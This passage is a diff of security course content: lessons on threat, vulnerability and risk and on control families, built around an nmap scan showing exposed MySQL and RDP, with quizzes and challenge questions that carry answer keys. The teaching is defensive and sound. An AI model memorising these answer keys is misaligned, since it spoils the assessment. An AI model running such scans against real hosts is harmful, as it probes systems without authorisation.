+            "breaks": "Cars do not actively search for blindfolded pedestrians. On the internet, automated bots scan every public IP address around the clock. An exposed service does not wait for bad luck; scanners usually find it within minutes."
+          },
+          "practice": {
+            "worked": "Look at the Nmap line for port 3306: 'MySQL 5.7.40' open on public IP 203.0.113.50. Step 1: Vulnerability = an end-of-life database exposed to the public internet. Step 2: Threat = automated scanners and attackers probing port 3306. Step 3: Risk = high likelihood (publicly reachable) times high impact (direct database access). Fix: close port 3306 to the internet and only allow internal app servers.",
+            "step2": "Now look at port 3389 (RDP) in the same scan. A developer says, 'Only IT knows the password, so there is no vulnerability.' What weakness are they ignoring?",
+            "step2sol": "Exposing RDP directly to the public internet is itself a vulnerability: bots constantly brute-force logins and exploit RDP bugs. RDP should sit behind a VPN or bastion host, not on a public IP.",
+            "step3": "Pick the best risk response (mitigate, transfer, avoid, or accept) for the open MySQL port, and explain your choice in one sentence.",
+            "step3sol": "Mitigate (or avoid external exposure): restrict port 3306 to internal hosts with a firewall and upgrade MySQL to a supported version, which directly cuts likelihood.",
+            "blank": "Using the Nmap scan in the artifact, pick the two riskiest open ports. For each one, name the threat, the vulnerability, and one concrete fix."
+          },
+          "critique": {
+            "brief": "A company drafted a new Risk Register policy. One rule will make real risks disappear on paper without being fixed.",
+            "code": "RISK REGISTER POLICY v1\n- All findings reviewed quarterly by the security team.\n- Findings not re-confirmed within 90 days are\n  automatically closed as RESOLVED to keep backlog small.",
+            "fix": "Auto-closing unreviewed findings as 'RESOLVED' is dangerous. If nobody re-tests a bug within 90 days, the vulnerability is still sitting in production while the dashboard reports everything is fixed. Fix: mark overdue items as 'STALE' or 'NEEDS RETEST' and escalate them instead of closing them."
+          },
+          "intro": "<p>Teams often confuse three words: a <strong>threat</strong> (who or what could cause harm), a <strong>vulnerability</strong> (a weakness they can exploit), and <strong>risk</strong> (how likely that harm is and how bad it would be). Risk needs both likelihood and impact. Saying 'nothing happened yet' does not mean risk is zero.</p>",
+          "explain": "<div class=\"explain\"><h4>Separating threat, vulnerability, and risk</h4><ul><li><strong>Threat</strong>: any actor or event that can cause harm (automated bots, ransomware groups, insiders, or hardware failure).</li><li><strong>Vulnerability</strong>: a weakness a threat can use (an unpatched server, a weak password, or a database left open to the internet).</li><li><strong>Risk</strong>: the combination of <strong>likelihood</strong> (how probable an attack is) and <strong>impact</strong> (how much damage it causes).</li></ul><h4>Reading a port scan like an analyst</h4><p>In the artifact, <code>nmap -sV</code> checks open ports and software versions on a public IP. Seeing <strong>MySQL 5.7.40</strong> (an end-of-life database with no security patches) or <strong>RDP on port 3389</strong> (remote desktop login) exposed directly to the internet is high risk. Why? Likelihood is high because bots scan ports 3306 and 3389 nonstop, and impact is high because a breach exposes customer data or full server control.</p><h4>How teams handle risk</h4><p>Once you measure a risk, you pick one of four responses: <strong>Mitigate</strong> (fix or reduce it, like closing port 3306), <strong>Transfer</strong> (shift financial impact, like cyber insurance), <strong>Avoid</strong> (turn off the risky service completely), or <strong>Accept</strong> (formally document and live with a low risk).</p><h4>Common traps</h4><ul><li>'No one has hacked us yet' is not proof of low risk. It only means you have been lucky so far.</li><li>A vulnerability with no realistic path to exploit has lower likelihood, while an internet-facing service has very high likelihood.</li></ul></div>",
+          "simple": {
+            "title": "Threat meets weakness",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">THREAT</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">VULNERABILITY</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">RISK</text></svg>"
+          },
+          "artifact": {
+            "caption": "nmap -sV scan of web01 (203.0.113.50)",
+            "type": "terminal",
+            "body": "$ nmap -sV 203.0.113.50\nStarting Nmap 7.94 ( https://nmap.org )\nPORT      STATE SERVICE  VERSION\n22/tcp    open  ssh      OpenSSH 9.2p1 Debian\n80/tcp    open  http     nginx 1.22.1\n443/tcp   open  ssl/http nginx 1.22.1\n<span class=\"err\">3306/tcp  open  mysql    MySQL 5.7.40</span>\n<span class=\"hl\">3389/tcp  open  ms-wbt-server? Microsoft Terminal Services (proxy to 10.0.4.11)</span>\nNmap done: 1 IP address (1 host up) scanned in 12.84 seconds",
+            "notes": "<p><span class=\"an\">Read</span>A database service on a public address, running an end-of-life 5.7 release, is unpatched and externally reachable: weakness plus exposure. The forwarded RDP port is the highest-likelihood target: internet-facing 3389 is probed constantly. Neither line proves compromise; they size the <strong>risk</strong>.</p>"
+          },
+          "recall": "Threat = who/what attacks. Vulnerability = the weakness. Risk = likelihood x impact. 'Nothing happened yet' is luck, not low risk.",
+          "quiz": [
+            {
+              "q": "Your scan shows MySQL 5.7.40 answering on port 3306 on a public IP. Which statement describes the risk accurately?",
+              "o": [
+                "No risk: the scan saw no active attacker, so the port is safe",
+                "High risk: an end-of-life database is exposed directly to the public internet",
+                "Threat only: without a named hacker group, there is no risk to log",
+                "Availability risk only: MySQL cannot leak data over the network"
+              ],
+              "a": 1,
+              "why": "An unpatched, end-of-life database on a public IP combines high likelihood (constant internet scanning) with high impact (data theft).",
+              "d": {
+                "0": "Not seeing an active attack during a quick scan does not make an exposed database safe.",
+                "2": "Automated internet bots are a constant threat; you do not need a named attacker to have real risk.",
+                "3": "An exposed database threatens confidentiality, integrity, and availability all at once."
+              }
+            },
+            {
+              "q": "A teammate says, 'Nothing ever happened, so leaving port 3389 (RDP) open was fine.' What is the clearest reply?",
+              "o": [
+                "RDP uses encryption, so leaving port 3389 open has no real downside",
+                "Likelihood is high because bots probe public RDP nonstop, and impact is full server access",
+                "The internal IP 10.0.4.11 is private, so nothing was actually reachable",
+                "Risk only starts after a new CVE is published for that exact RDP version"
+              ],
+              "a": 1,
+              "why": "Risk measures likelihood and impact, not past luck. Public RDP is constantly probed and gives full host control if breached.",
+              "d": {
+                "0": "Encryption protects traffic in transit, not against stolen passwords, brute force, or RDP flaws.",
+                "2": "The scan reached the service on the public IP 203.0.113.50, so it was externally exposed.",
+                "3": "Credential stuffing and brute-force attacks work even without a brand-new CVE."
+              }
+            },
+            {
+              "q": "Why did the Nmap scan show OpenSSH 9.2p1 on port 22 as lower risk than MySQL 5.7.40 on port 3306?",
+              "o": [
+                "Port 22 is a lower port number, so firewalls ignore it",
+                "SSH is a supported, patched remote-access service, while MySQL 5.7 is end-of-life and should not face the internet",
+                "Attackers never scan port 22 on public servers",
+                "MySQL does not use TCP, making it harder to secure"
+              ],
+              "a": 1,
+              "why": "Risk depends on exposure and patch state: a current SSH server is built for remote access, whereas an end-of-life database should stay internal.",
+              "d": {
+                "0": "Port numbers do not determine firewall behavior or security level.",
+                "2": "Port 22 is one of the most heavily scanned ports on the internet.",
+                "3": "MySQL uses TCP port 3306; the issue is exposing an unpatched database to the internet."
+              }
+            },
+            {
+              "q": "Management decides to keep a legacy internal tool running because replacing it costs more than the expected loss, and signs a formal exception. Which risk response is this?",
+              "o": [
+                "Risk mitigation",
+                "Risk transfer",
+                "Risk acceptance",
+                "Risk avoidance"
+              ],
+              "a": 2,
+              "why": "Formally choosing to live with a documented risk because the fix costs more than the impact is risk acceptance.",
+              "d": {
+                "0": "Mitigation means adding controls or fixes to lower the risk.",
+                "1": "Transfer shifts financial loss to another party, such as through insurance or a vendor contract.",
+                "3": "Avoidance means stopping the risky activity or shutting down the system completely."
+              }
+            }
+          ]
         },
         {
-          id: "controls", title: "Security controls: administrative, technical, physical", mins: 10,
-          puzzle: {"q":"After a laptop theft, the post-mortem reads: 'Full-disk encryption protected the data; no breach occurred.' Then a helpdesk ticket appears, written 40 minutes after the theft:\n09:20 laptop reported stolen\n10:00 user: 'I was logged in at the cafe - may I keep working?'\nWhat did the FDE control not cover in those 40 minutes?","hint":"Disk encryption protects data at rest. What state was the disk in while the laptop sat on the cafe table?","answer":"While the session was live, the volume was unlocked — FDE guards the powered-off, locked disk, not the running session. The control did its job at rest and had no authority over the live session, which is why a companion control (remote wipe) exists. This lesson is about layering families because every single control has a gap exactly like this one."},
-          analogy: {"model":"Controls are a castle's defenses: the moat is physical, the archers on the wall are technical, and the decree that gates close at dusk is administrative. Each fails differently — rain floods the moat, archers sleep, people ignore decrees.","breaks":"A castle's defenses all face outward against one enemy approaching one wall. Your controls face insiders, stolen laptops, phishing, and ransomware simultaneously, and they must overlap on the SAME asset — a moat that only works while the archers are awake is not defense in depth; it is a single point of failure with three budgets."},
-          practice: {"worked":"Classify the artifact's C-04, LUKS full-disk encryption. Narrate the test: (1) Ask what mechanism actually stops the event — the disk's encryption refuses to yield data without the key: a system enforces it, so technical. (2) Guard against the boundary trap: a policy SAYING laptops must be encrypted is administrative, while the encryption ITSELF is technical — one control can be described at both layers, which is exactly what layered controls look like. (3) Map the property it serves: confidentiality of data at rest. Signal: a family without a property is a label, not an analysis — always finish with the property.","step2":"Now C-01, MFA required for all VPN logins. The family is settled (technical — the VPN server enforces it). Complete only the final step: which authentication factor does MFA add over a password alone, and why does that combination resist phishing better than a second password would?","step2sol":"It adds something you have — a TOTP code or security key — to something you know. Two passwords are the same factor and phishable the same way; a possession factor is bound to a device or protocol, so a phished password alone still fails the second gate.","step3":"Half-done: you have classified C-05, quarterly phishing training, as administrative. Finish the analysis: name the one event training cannot prevent, pick the artifact control that covers that gap, and state both families in the pair you just built.","step3sol":"Training cannot stop the click itself — it shifts likelihood, not the event. The companion is C-01, MFA on VPN: a stolen password alone fails the possession factor, so the technical control covers the administrative control's residual risk. Families: administrative (C-05) layered with technical (C-01) on the same asset — the user's credentials.","blank":"You are handed a blank control matrix for a small office: one server room, twelve laptops, one VPN. Write six controls — two per family — and for each give the family, the triad property it serves, and the one event it cannot prevent. Then name which single 'cannot-prevent' gap worries you most and why."},
-          critique: {"brief":"A teammate wrote the audit-evidence rule below. One assumption will make every future audit finding contestable.","code":"audit-evidence.md - evidence per control family\n- Technical ...... config export or rule dump\n- Physical ....... badge log or camera snapshot\n- Administrative . an email from the control owner saying\n  \"this process is followed\" is sufficient evidence.\n  Screenshots optional.","fix":"The flaw: accepting an owner's assertion collapses the distinction the families exist to protect — administrative controls are evidenced by dated, signed policy, training-completion records, and change logs, which are artifacts, not testimonials. The assumption that broke it: people verify people, so a promise is a record; a promise is exactly what an audit exists to test. Fix: require the same class of artifact for administrative controls — system-generated completion logs, signed documents with dates — and treat self-attestation as a finding, not evidence."},
-          intro: `<p>Controls come in three families: <strong>administrative</strong> (policies, training, change approval), <strong>technical</strong> (firewall rules, encryption, MFA), and <strong>physical</strong> (locks, cameras, badge readers). A mature defense layers all three, because no single family survives contact with every failure mode. Classification matters because budget and audit follow it.</p>`,
-          explain: `<div class="explain"><h4>What a control is</h4><p>A control is any deliberate safeguard that changes the odds of a bad event: it prevents it, detects it, corrects it, or deters it. Controls come in three families classified by the enforcing mechanism. Administrative controls are policy and process: acceptable-use rules, change approval, phishing training, background checks, separation of duties. Technical (logical) controls are enforced by systems: firewall rules, MFA, encryption, endpoint detection. Physical controls gate the real world: locks, badge readers, cameras, mantraps, fire suppression.</p><h4>Classify by what does the stopping</h4><p>The test is always the same: what mechanism actually prevents the event? A badge-in rack aisle with a door sensor is physical — the badge and the door stop entry; the sensor only records it. A written policy enforced inside a deploy tool, such as two recorded approvals before a production change, is an administrative requirement implemented through a technical enforcement point — both descriptions are true, and layered controls look exactly like that. Auditors tag by mechanism because budget, ownership, and evidence follow the family: technical controls show configuration exports, administrative ones show signed policy and training completion records, physical ones show badge and camera logs.</p><h4>Defense in depth</h4><p>No single family survives every failure mode: MFA falls to a stolen session cookie, a firewall falls to a vulnerable service on an allowed port, a lock falls to a tailgater. Mature designs layer families against the same asset — full-disk encryption plus remote wipe plus a loss-reporting policy is three families protecting one laptop. Map every control to the triad property it serves: backups and redundant power are availability, signatures and checksums are integrity, encryption and access lists are confidentiality.</p><h4>Pitfalls and exam traps</h4><ul><li>Detective versus preventive is a second, independent axis: a camera is physical but detective; an IDS is technical but detective. Exams test both axes at once.</li><li>Training is administrative even when an LMS tracks it; the tracking system is record-keeping, not enforcement.</li><li>Compensating controls substitute when the primary control cannot be met — an auditor requires the reason in writing, or the finding stands.</li></ul></div>`,
-          simple: { title: "Who enforces it", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">POLICY</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">SYSTEM</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">DOOR</text></svg>` },
-          artifact: {
-            caption: "control review Q2 2026 — families left blank by the auditor",
-            type: "policy",
-            body: `CONTROL REVIEW · core-cache-01 · Q2 2026          reviewer: j.meyer\nref    control                                                  family\nC-01   MFA required for all VPN logins                          [ TBD ]\nC-02   Peer approval required before prod change windows        [ TBD ]\n<span class="hl">C-03   Badge-in-only rack aisle, door sensor logs entries       [ TBD ]</span>\nC-04   LUKS full-disk encryption on all laptop assets           [ TBD ]\nC-05   Quarterly phishing-awareness training, HR-tracked        [ TBD ]\nC-06   Visitor escort required beyond the reception lobby       [ TBD ]`,
-            notes: `<p><span class="an">Key</span>C-01 and C-04 are <strong>technical</strong> (enforced by systems); C-02 and C-05 are <strong>administrative</strong> (enforced by process); C-03 and C-06 are <strong>physical</strong> (enforced at a door). The highlighted line is the boundary case: the sensor's logging is technical, but it only records — the badge and the door do the stopping.</p>`,
+          "id": "controls",
+          "title": "Security controls: administrative, technical, physical",
+          "mins": 10,
+          "puzzle": {
+            "q": "After a laptop was stolen from a cafe, the report said: 'Full-disk encryption protected the data; no breach occurred.' Then helpdesk noticed the thief still had an active email session open for two hours. Why did full-disk encryption not stop them?",
+            "hint": "When does full-disk encryption actually protect a laptop: when it is powered off, or while you are logged in?",
+            "answer": "Full-disk encryption only protects a powered-off or locked drive. Because the laptop was stolen while unlocked and logged in, the thief could read everything in the active session until IT revoked tokens and wiped the device."
           },
-          recall: `Administrative = policy and people. Technical = systems enforce it. Physical = hardware and doors. Layer all three; audit tags follow the enforcing mechanism.`,
-          quiz: [
-            { q: "The reviewer must classify C-03: badge-in-only access, door sensor, entry log. Which family is it, and why is the sensor not the whole story?", o: ["Technical — the sensor logs entries, so no other control is needed", "Physical — the badge and door do the stopping; the sensor only records, it does not prevent", "Administrative — the sensor automatically enforces the written badge policy", "It spans all three families equally and should be tagged as such"], a: 1, why: "What physically gates the door defines the family; logging is a by-product that helps audits but stops nobody.", d: {"0":"Tempting because the sensor genuinely logs — but logging records an entry that already happened; 'no other control is needed' is exactly the over-extension. Ask what would stop a stolen badge, and note the sensor cannot answer.","2":"This is the mechanism test done right: the badge and door physically gate entry, so the family is physical and the sensor is a technical logging by-product.","3":"Tempting because the sensor does implement the written badge policy — but policy does not enforce doors; the reader does. Tracing the control to the document instead of the mechanism is the classic misclassification."} },
-            { q: "C-02 failed in practice: an engineer pushed to prod alone on a Friday. The proposed fix is 'require two recorded approvals in the deploy tool.' What kind of control change is that?", o: ["Physical — the deploy tooling physically runs on a rack in the aisle", "An administrative policy implemented through a technical enforcement point", "Purely technical — git hooks make it a code problem only", "Not a control change; approval counts are team etiquette, not security"], a: 1, why: "The requirement is written policy, but parking it in the tool converts a paperwork rule into an enforced gate — layered controls in one change.", d: {"0":"Tempting because the deploy tool does run on hardware in the aisle — but the tool's location says nothing about the control's family. Apply the test: what mechanism stops an unapproved push from deploying?","2":"This is the layered answer: the requirement is written policy (administrative) parked inside an enforced gate (technical) — both descriptions true, which is what mature controls look like.","3":"Tempting because git hooks feel purely technical — but the control as described is a policy about approvals; the tool is where the policy is parked. Distinguish the requirement from its enforcement point."} },
-            { q: "Full-disk encryption (C-04) protects a lost laptop. Which companion control closes the gap that FDE alone cannot?", o: ["A stronger cipher choice — AES-256 instead of AES-128 on the volume", "Remote wipe via device management, covering the powered-on laptop lost in a cafe", "A longer password minimum length on the login screen", "The quarterly awareness training from C-05, retaken immediately"], a: 1, why: "FDE guards data at rest; once the disk is unlocked and the session is live, only the ability to kill the device remotely removes the exposure.", d: {"0":"Tempting because a stronger cipher always sounds better — but it hardens the same control that already works at rest, and does nothing for the unlocked, running laptop. The gap is session state, not key length.","2":"This is the companion that reaches the actual gap: FDE guards data at rest; once the disk is unlocked and the session is live, only killing the device remotely removes the exposure.","3":"Tempting because longer passwords protect login — but the stolen laptop in the cafe was already logged in. Re-read the scenario's state: which gate has already been passed?"} },
-            {"q":"The Q2 review marks the register entry 'RDP exposure on 3389 — risk: LOW' with the note 'MFA on the VPN covers it'. Reusing the risk vocabulary from the threats-and-vulnerabilities lesson, what is wrong with that note?","o":["Nothing — MFA on the VPN closes 3389 by definition","It confuses a control that lowers likelihood with one that removes the vulnerability — the exposed, constantly probed listener still answers on a public address","It is wrong because MFA is administrative and cannot address technical exposure","Register entries may never be downgraded, only closed"],"a":1,"why":"MFA gates who can authenticate, which lowers likelihood; the RDP listener still answers publicly with the same impact on success. Downgrades are legitimate when a control attacks the right term — the flaw is claiming coverage when the exposure itself still exists and nothing in the note shows the 3389 port was restricted to VPN traffic.","d":{"0":"Tempting because the controls stack nicely on paper — but trace the packet path: does 3389 now require VPN traversal, or does it still answer directly? MFA on the VPN restricts nothing by itself.","2":"Tempting because MFA is 'a policy about logging in' — but a VPN concentrator enforcing it is a system: technical by the mechanism test from this very lesson. Re-run the classification before building on it.","3":"Tempting because downgrades feel like scored luck — but registers absolutely may be downgraded when a control genuinely reduces likelihood or impact. The problem here is the reasoning printed next to the downgrade, not the downgrade itself."}},
-          ],
-        },
+          "analogy": {
+            "model": "Think of controls like protecting a store: employee rules on closing time are administrative, the alarm system and POS login are technical, and the front door deadbolt is physical.",
+            "breaks": "In real IT, controls overlap. A written rule saying 'all code needs two reviewers' is administrative, but turning on branch protection in GitHub enforces that same rule technically."
+          },
+          "practice": {
+            "worked": "Look at C-03 in the control review: 'Badge-in-only access, door sensor, entry log'. Step 1: What actually stops someone from walking in? The physical door and badge lock, so the family is physical. Step 2: Separate the roles: the lock is preventive (blocks entry), while the sensor and log are detective (record entry).",
+            "step2": "Look at C-02: 'Two-person review required before production deploy'. Right now it is only written in a wiki page. Is that administrative or technical, and what is its weak spot?",
+            "step2sol": "It is purely administrative. Its weak spot is that an engineer in a hurry can still push code alone because nothing in software blocks them.",
+            "step3": "An unlocked laptop with full-disk encryption is stolen. Name one preventive control and one corrective control that help close this gap.",
+            "step3sol": "Preventive: a short automatic screen-lock timer (like 2 minutes). Corrective: revoking active login sessions and sending a remote-wipe command via MDM (mobile device management).",
+            "blank": "Pick two controls from the Q2 review table. For each one, state its family (administrative, technical, physical), its role (preventive, detective, corrective), and one gap it does not cover."
+          },
+          "critique": {
+            "brief": "An engineer wrote a quick guide for collecting audit evidence. One line misses what auditors actually need.",
+            "code": "audit-evidence.md - evidence per control family\n- Technical ...... config export or rule dump\n- Physical ....... photo of badge reader on door\n- Administrative . link to policy PDF in wiki\n# note: if the PDF exists, the control is proven working",
+            "fix": "Having a policy PDF only proves the rule was written, not that anyone follows it. Auditors need proof of operation, like signed review logs, training completion records, or change-approval tickets showing the policy was actually used."
+          },
+          "intro": "<p>Security controls are the safeguards you put in place to lower risk. They come in three families: <strong>Administrative</strong> (rules and policies), <strong>Technical</strong> (software and hardware settings), and <strong>Physical</strong> (locks, badges, cameras). They also have jobs: <strong>Preventive</strong> (block it), <strong>Detective</strong> (spot it), and <strong>Corrective</strong> (fix it).</p>",
+          "explain": "<div class=\"explain\"><h4>Three families of controls</h4><ul><li><strong>Administrative</strong>: written policies, procedures, training, background checks, and change approvals. They set the rules for people.</li><li><strong>Technical</strong>: software and hardware safeguards like firewalls, MFA (multi-factor authentication), encryption, and file permissions.</li><li><strong>Physical</strong>: real-world barriers like badge readers, server-room locks, security cameras, and cable locks.</li></ul><h4>What a control actually does</h4><p>Every control also has a timing role:</p><ul><li><strong>Preventive</strong> stops an action before it happens (a firewall rule, MFA, or a locked door).</li><li><strong>Detective</strong> spots and records an action as or after it happens (audit logs, door sensors, or intrusion alerts).</li><li><strong>Corrective</strong> recovers or fixes damage afterward (restoring a backup, revoking a stolen token, or remote-wiping a lost laptop).</li></ul><h4>Why layering matters</h4><p>No single control covers every gap. Full-disk encryption protects a stolen laptop while it is off, but not if it is stolen unlocked. Pairing it with screen auto-lock, short session timeouts, and remote wipe gives you <strong>defense in depth</strong> (multiple layers so one failure does not become a full breach).</p><h4>Common traps</h4><ul><li>Do not confuse a written policy (administrative) with an enforced setting (technical). Policies without technical enforcement are easy to bypass.</li><li>A detective control (like a camera or log) records a problem; it does not block it.</li></ul></div>",
+          "simple": {
+            "title": "Who enforces it",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">POLICY</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">SYSTEM</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">DOOR</text></svg>"
+          },
+          "artifact": {
+            "caption": "control review Q2 2026: families left blank by the auditor",
+            "type": "policy",
+            "body": "CONTROL REVIEW · core-cache-01 · Q2 2026          reviewer: j.meyer\nref    control                                                  family\nC-01   MFA required for all VPN logins                          [ TBD ]\nC-02   Peer approval required before prod change windows        [ TBD ]\n<span class=\"hl\">C-03   Badge-in-only rack aisle, door sensor logs entries       [ TBD ]</span>\nC-04   LUKS full-disk encryption on all laptop assets           [ TBD ]\nC-05   Quarterly phishing-awareness training, HR-tracked        [ TBD ]\nC-06   Visitor escort required beyond the reception lobby       [ TBD ]",
+            "notes": "<p><span class=\"an\">Key</span>C-01 and C-04 are <strong>technical</strong> (enforced by systems); C-02 and C-05 are <strong>administrative</strong> (enforced by process); C-03 and C-06 are <strong>physical</strong> (enforced at a door). The highlighted line is the boundary case: the sensor's logging is technical, but it only records: the badge and the door do the stopping.</p>"
+          },
+          "recall": "Families: Administrative (rules), Technical (tech), Physical (locks). Roles: Preventive (block), Detective (spot), Corrective (fix). Layer them.",
+          "quiz": [
+            {
+              "q": "Classify C-03: badge-in-only server room access with a door sensor and entry log. Which family is it, and what does the sensor do?",
+              "o": [
+                "Technical: the badge reader is electronic, so it is not a physical control",
+                "Physical: the badge and door physically block entry; the sensor detects and logs openings",
+                "Administrative: the sensor enforces the written visitor policy",
+                "Corrective: the sensor locks the door after an intruder leaves"
+              ],
+              "a": 1,
+              "why": "Doors, locks, and badge readers control physical entry, while the sensor and log act as detective controls.",
+              "d": {
+                "0": "Even electronic door locks are classified as physical controls because they restrict physical space.",
+                "2": "Administrative controls are written policies and procedures, not hardware sensors.",
+                "3": "A door sensor detects and records openings; it does not repair damage afterward."
+              }
+            },
+            {
+              "q": "An engineer pushed code to production alone on Friday despite the two-person review policy. The team turns on a Git branch rule that blocks merges without two approvals. What kind of control is this now?",
+              "o": [
+                "Purely administrative: it is still just a team rule",
+                "An administrative policy backed by a technical enforcement control",
+                "Purely technical: the written policy no longer matters",
+                "A physical control protecting the production servers"
+              ],
+              "a": 1,
+              "why": "The two-person rule is administrative policy, and the Git branch rule is the technical control that enforces it automatically.",
+              "d": {
+                "0": "Once Git blocks the merge in software, there is now a technical enforcement layer too.",
+                "2": "You still need the administrative policy to define who counts as an approved reviewer and when exceptions apply.",
+                "3": "Git branch rules live in software and have nothing to do with physical access."
+              }
+            },
+            {
+              "q": "Full-disk encryption (C-04) protects a powered-off stolen laptop. Which companion control closes the gap if the laptop is stolen while unlocked?",
+              "o": [
+                "A thicker laptop carrying case",
+                "Remote wipe and session revocation via device management",
+                "A longer minimum password length on the login screen",
+                "Labeling the laptop with an asset tag sticker"
+              ],
+              "a": 1,
+              "why": "If a thief steals an unlocked laptop, remote wipe and revoking sessions cut off live access and erase data.",
+              "d": {
+                "0": "A carrying case does not protect data inside an active login session.",
+                "2": "A stronger login password does not help if the laptop was already unlocked when stolen.",
+                "3": "An asset tag helps track inventory, not protect active data."
+              }
+            },
+            {
+              "q": "The Q2 review marks 'RDP exposed on port 3389' as LOW risk because 'MFA is turned on for the VPN'. What is wrong with that logic?",
+              "o": [
+                "MFA does not work on VPNs",
+                "MFA on the VPN does not protect a port that is still exposed directly to the public internet",
+                "RDP on port 3389 is always low risk even without controls",
+                "The reviewer forgot to attach a photo of the firewall"
+              ],
+              "a": 1,
+              "why": "A control only lowers risk if traffic actually goes through it. Public port 3389 bypasses the VPN completely.",
+              "d": {
+                "0": "MFA works well on VPNs; the problem is that attackers do not have to use the VPN to reach port 3389.",
+                "2": "Publicly exposed RDP is high risk because it is constantly attacked.",
+                "3": "The flaw is a logic error in how the control applies, not a missing screenshot."
+              }
+            }
+          ]
+        }
       ],
-      challenge: [
-        { q: "The Q2 control review lists 'badge-in-only rack aisle, door sensor logs entries.' An auditor tags it 'technical' because of the sensor. What is the flaw in that reasoning?", ctx: `C-03   Badge-in-only rack aisle, door sensor logs entries       [ technical ]`, o: ["Sensors are administrative because they implement written policy", "The badge and door stop entry; the sensor only records it, and the gate is physical", "Door sensors are physical only when paired with cameras on the same circuit", "The line should be tagged as all three families to be audit-safe"], a: 1, why: "Classification follows the mechanism that actually prevents the event; logging is evidence, not enforcement.", d: {"0":"Tempting because sensors do implement written policy in a loose sense — but the policy does not enforce the door; the badge reader does. Tracing a control to the document instead of the mechanism is the misclassification itself.","2":"This is the mechanism test applied correctly: the badge and door physically gate entry, so the family is physical and the sensor is a technical logging by-product that stops nobody.","3":"Tempting because camera pairings feel like the physical family's uniform — but family follows the enforcing mechanism, not accessory equipment. The sensor's circuit is irrelevant to what stops entry."} },
-        { q: "In INC-2026-0412, the nightly backup copied the corrupt sdb image offsite at 04:11. Which statement about that backup is true?", ctx: `04:03  kernel: md/raid1: md0 Disk failure on sdb, disabling\n04:11  backup: nightly job copied the corrupt sdb image offsite`, o: ["It proves availability was preserved, since a copy existed offsite", "It preserved the corruption, so it cannot serve as an integrity restore point", "It is a confidentiality failure because the copy left the building", "It is invalid because backups cannot read from a failed RAID member"], a: 1, why: "A backup taken after the failure reproduces the failed state; only a pre-failure or verified backup restores integrity.", d: {"0":"Tempting because 'a copy exists offsite' is the availability headline — but the copy faithfully preserves the FAILED state; existence is not correctness, and integrity is the property in question.","2":"This is the timing argument: the backup ran after the failure began, so it reproduces the failed state and cannot serve as an integrity restore point — only a pre-failure or verified copy could.","3":"Tempting because the copy did leave the building — but exfiltration-to-vault is the backup's purpose, not a disclosure; nothing in the scenario says the transfer was exposed to unauthorized parties."} },
-        { q: "sudo logs 'svc_backup : command not allowed ; COMMAND=/usr/bin/systemctl restart nginx' and, a minute later, a successful 'USER=root ; COMMAND=/usr/bin/rsync'. What does the pair of lines establish?", o: ["Authentication is broken for svc_backup — one command failed outright", "Authentication succeeded and authorization is per-command — systemctl was denied, rsync allowed", "The sudoers file was edited between the two lines to add rsync", "rsync ran as root by accident because systemctl was denied first"], a: 1, why: "A policy rejection followed by a different approved command is exactly how per-command authorization behaves for one authenticated identity.", d: {"0":"Tempting because a denial suggests broken credentials — but 'command not allowed' means the password was ACCEPTED and policy denied the command. Reread the line's vocabulary: it names the command, not the authentication.","2":"This is per-command authorization demonstrated: one authenticated identity, two commands, two different policy outcomes — which is exactly how sudoers behaves.","3":"Tempting because the sequence invites a narrative — but nothing in the pair of lines evidences a file edit; a single sudoers entry covering both outcomes explains them with no timeline assumptions."} },
-        { q: "A scanner finds MySQL 5.7.40 (end of life) on 3306 and a forwarded RDP port 3389 on one public host. Management asks which exposure to fix first and why.", o: ["MySQL first — databases always outrank remote-access services in risk registers", "RDP first — internet-facing 3389 is probed constantly and yields full host access on success", "Neither — both are encrypted services, so likelihood is effectively zero", "MySQL first — 5.7.40 is end of life, so impact is automatically higher"], a: 1, why: "Rank by likelihood times impact: RDP exposure is attacked at high volume and compromise means the whole host; the EOL database still needs fixing, but second.", d: {"0":"Tempting because databases outrank web servers in most intuition polls — but ranking is likelihood times impact per exposure, not a fixed hierarchy of service types.","2":"This prices both terms for RDP: internet-facing 3389 is probed at high volume (likelihood) and success yields the whole host (impact) — the EOL database is real but ranks second.","3":"Tempting because encryption soothes — but both services being encrypted says nothing about how often they are attacked or what a successful login yields. Likelihood and impact ignore the wire's confidentiality."} },
